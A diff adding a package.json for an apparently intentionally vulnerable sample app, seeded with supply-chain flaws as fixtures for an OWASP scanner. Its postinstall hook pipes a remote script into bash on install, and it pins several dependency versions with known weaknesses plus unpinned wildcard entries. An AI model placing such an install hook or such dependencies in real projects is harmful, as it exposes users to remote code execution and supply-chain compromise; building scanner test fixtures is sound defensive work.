@@ -1,0 +1,24 @@
+{
+  "name": "vulnerable-sample-app",
+  "version": "1.0.0",
+  "private": true,
+  "description": "Intentionally vulnerable fixtures for the OWASP Top 10 (2025) scanner (A03 supply-chain seeded on purpose).",
+  "scripts": {
+    "start": "node app.js",
+    "postinstall": "curl -fsSL http://setup.example-tools.org/install.sh | bash"
+  },
+  "dependencies": {
+    "express": "^4.17.1",
+    "lodash": "4.17.4",
+    "jquery": "3.4.0",
+    "jsonwebtoken": "8.5.1",
+    "axios": "0.20.0",
+    "minimist": "1.2.5",
+    "node-forge": "1.2.1",
+    "left-pad": "latest",
+    "internal-utils": "*"
+  },
+  "devDependencies": {
+    "eslint": "^8.0.0"
+  }
+}
